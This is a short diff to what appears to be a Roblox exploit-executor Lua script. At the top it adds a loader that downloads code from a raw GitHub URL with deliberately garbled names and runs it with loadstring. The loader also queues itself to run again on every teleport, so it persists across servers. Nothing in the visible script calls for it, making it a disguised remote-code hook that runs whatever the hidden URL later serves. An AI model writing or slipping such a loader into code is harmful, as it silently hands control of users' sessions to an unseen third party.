@@ -1,3 +1,11 @@
+local scriptURL = "https://raw.githubusercontent.com/POLIKMUJYHWSDERTFUYGUH/-_-P-OL-IKUJH/refs/heads/main/%2B_)O)OILJKJNAWSERDT"
+
+if type(queue_on_teleport) == "function" then
+    queue_on_teleport([[
+        loadstring(game:HttpGet("]] .. scriptURL .. [["))()
+    ]])
+end
+
 if game.PlaceId == 119326657442704 then
 
 	local num = 1
